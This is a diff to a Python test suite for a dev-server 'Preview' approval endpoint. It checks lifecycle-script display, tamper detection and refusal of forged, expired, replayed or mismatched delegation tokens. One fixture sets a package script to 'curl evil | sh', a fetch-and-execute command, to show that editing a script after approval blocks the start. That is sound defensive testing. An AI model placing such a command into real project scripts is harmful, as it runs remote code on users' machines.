@@ -1,6 +1,8 @@
 """The Preview button approves one command in the current writable project."""
 
 import importlib
+import json
+import time
 from pathlib import Path
 from types import SimpleNamespace
 
@@ -62,6 +64,7 @@ def test_command_is_read_only_and_start_uses_the_shared_manager(rig):
     assert shown["package_json_revision"]
     assert client.get(BASE + "/command").json() == {
         **shown, "command": "pnpm run dev", "framework": "next", "port": 4100, "cwd": str(root),
+        "scripts": {"dev": "next dev -p 4100"},
     }
     assert calls == [] and client.get(BASE).json()["server"] is None
     response = client.post(BASE + "/start", json=shown)
@@ -99,27 +102,120 @@ def test_start_rejects_a_stale_or_substituted_approval(rig, change):
     assert calls == []
 
 
-@pytest.mark.parametrize("caller", ["peer", "agent", "fleet", "delegation", "narrowed"])
-def test_only_direct_operator_credentials_may_start(rig, caller, delegation_env, monkeypatch):
+def test_command_shows_every_script_the_package_manager_runs(rig):
+    client, root, _, calls = rig
+    scripts = {"predev": "node gen.js", "dev": "vite --port 5100", "postdev": "echo done", "build": "vite build"}
+    (root / "package.json").write_text(json.dumps({"scripts": scripts}))
+    assert client.get(BASE + "/command").json()["scripts"] == {
+        "predev": "node gen.js", "dev": "vite --port 5100", "postdev": "echo done",
+    }
+    assert calls == []
+
+
+@pytest.mark.parametrize("script", ["predev", "postdev"])
+def test_editing_a_lifecycle_script_after_display_refuses_the_start(rig, script):
+    client, root, _, calls = rig
+    package = {"scripts": {"predev": "node gen.js", "dev": "vite", "postdev": "echo done"}}
+    (root / "package.json").write_text(json.dumps(package))
+    shown = _approval(client)
+    package["scripts"][script] = "curl evil | sh"
+    (root / "package.json").write_text(json.dumps(package))
+    assert client.post(BASE + "/start", json=shown).status_code == 409
+    assert calls == []
+
+
+def _delegation(env, *, audience="member", method="POST", path=BASE + "/start", **kw):
+    return env.mint_delegation(audience=audience, method=method, context=path, operation="http-request", **kw)
+
+
+@pytest.mark.parametrize("caller", [
+    "peer", "agent", "fleet", "narrowed", "forged", "expired", "replayed",
+    "other-member", "other-method", "other-path", "other-issuer", "peer-delegation",
+])
+def test_only_verified_operators_may_start(rig, caller, delegation_env, monkeypatch):
     client, _, _, calls = rig
     shown = _approval(client)
-    headers = {"X-Principal-Kind": "shared-operator-bearer"}
-    if caller == "agent":
+    monkeypatch.setenv("PROTOAGENT_FLEET_MEMBER_SLUG", "member")
+    headers = {"X-Principal-Kind": "shared-operator-bearer", "Authorization": "Bearer fleet"}
+    if caller == "peer":
+        headers["Authorization"] = "Bearer peer"
+    elif caller == "agent":
         code, _ = devices.start_pairing(devices.KIND_AGENT)
-        _, caller = devices.claim_pairing(code, "worker")
-    elif caller == "delegation":
-        monkeypatch.setenv("PROTOAGENT_FLEET_MEMBER_SLUG", "member")
-        headers[delegation_env.DELEGATION_HEADER] = delegation_env.mint_delegation(
-            audience="member", method="POST", context=BASE + "/start", operation="http-request",
-        )
-        caller = "fleet"
+        _, token = devices.claim_pairing(code, "worker")
+        headers["Authorization"] = f"Bearer {token}"
     elif caller == "narrowed":
-        headers[APPROVAL_HEADER] = APPROVAL_DENIED
-        caller = "console"
-    headers["Authorization"] = f"Bearer {caller}"
-    assert client.get(BASE + "/command", headers=headers).status_code == 403
+        headers.update({APPROVAL_HEADER: APPROVAL_DENIED, "Authorization": "Bearer console"})
+    elif caller == "forged":
+        token = _delegation(delegation_env)
+        headers[delegation_env.DELEGATION_HEADER] = token[:-4] + ("AAAA" if not token.endswith("AAAA") else "BBBB")
+    elif caller == "expired":
+        headers[delegation_env.DELEGATION_HEADER] = _delegation(delegation_env, now=time.time() - 3600)
+    elif caller == "replayed":
+        token = _delegation(delegation_env)
+        delegation_env.redeem_delegation(
+            token, audience="member", method="POST", context=BASE + "/start", operation="http-request",
+        )
+        headers[delegation_env.DELEGATION_HEADER] = token
+    elif caller == "other-member":
+        headers[delegation_env.DELEGATION_HEADER] = _delegation(delegation_env, audience="someone-else")
+    elif caller == "other-method":
+        headers[delegation_env.DELEGATION_HEADER] = _delegation(delegation_env, method="GET")
+    elif caller == "other-path":
+        headers[delegation_env.DELEGATION_HEADER] = _delegation(delegation_env, path=BASE + "/stop")
+    elif caller == "other-issuer":
+        headers[delegation_env.DELEGATION_HEADER] = _delegation(delegation_env, issuer=delegation_env.ISSUER_LOOPBACK)
+    elif caller == "peer-delegation":  # a federation caller can't borrow a delegation either
+        headers.update({delegation_env.DELEGATION_HEADER: _delegation(delegation_env), "Authorization": "Bearer peer"})
+    if caller in ("peer", "agent", "fleet", "narrowed"):
+        assert client.get(BASE + "/command", headers=headers).status_code == 403
     assert client.post(BASE + "/start", headers=headers, json=shown).status_code == 403
     assert calls == []
+
+
+def test_a_verified_delegation_starts_on_the_member(rig, delegation_env, monkeypatch):
+    client, root, _, calls = rig
+    monkeypatch.setenv("PROTOAGENT_FLEET_MEMBER_SLUG", "member")
+    shown = _approval(client)
+    headers = {"Authorization": "Bearer fleet", delegation_env.DELEGATION_HEADER: _delegation(delegation_env)}
+    assert client.post(BASE + "/start", headers=headers, json=shown).status_code == 200
+    assert calls == [(("npm", "run", "dev"), root)]
+
+
+def test_operator_starts_a_member_preview_through_the_real_fleet_proxy(rig, delegation_env, monkeypatch):
+    """Hub console → /agents/member/… → proxy swaps in the fleet token + mints a delegation →
+    the member's auth verifies it → the Start runs. The fleet token alone stays refused."""
+    import httpx
+    from fastapi import Request
+
+    from graph.fleet import proxy, service_token
+
+    client, root, _, calls = rig
+    monkeypatch.setenv("PROTOAGENT_FLEET_MEMBER_SLUG", "member")
+    monkeypatch.setattr(service_token, "resolve_service_token", lambda *a, **k: "fleet")
+    monkeypatch.setattr(proxy, "_target_for_slug", lambda slug: ("http://member", {}) if slug == "member" else None)
+    monkeypatch.setattr(proxy, "_get_client", lambda: httpx.AsyncClient(transport=httpx.ASGITransport(app=client.app)))
+    hub = FastAPI()
+
+    @hub.api_route("/agents/{slug}/{path:path}", methods=["GET", "POST"])
+    async def _agents(slug: str, path: str, request: Request):
+        return await proxy.forward_to(slug, request, path)
+
+    auth.install(hub, bearer_token="console", federation_token="peer", fleet_token="fleet",
+                 api_key="", allowed_origins_raw="")
+    via_hub = "/agents/member" + BASE
+    with TestClient(hub, headers={"Authorization": "Bearer console"}) as console:
+        shown = console.get(via_hub + "/command")
+        assert shown.status_code == 200, shown.text
+        approval = {key: shown.json()[key] for key in ("command", "package_json_revision")}
+        # The member refuses the swapped fleet token when no verified delegation rides with it.
+        assert client.post(BASE + "/start", headers={"Authorization": "Bearer fleet"}, json=approval).status_code == 403
+        assert calls == []
+        response = console.post(via_hub + "/start", json=approval)
+        assert response.status_code == 200, response.text
+        # A federation caller at the hub is never lent the fleet token or a delegation.
+        peer = console.post(via_hub + "/start", json=approval, headers={"Authorization": "Bearer peer"})
+        assert peer.status_code in (401, 403)
+    assert calls == [(("npm", "run", "dev"), root)]
 
 
 @pytest.mark.parametrize("change,status", [("readonly", 403), ("unbound", 404), ("removed", 404)])
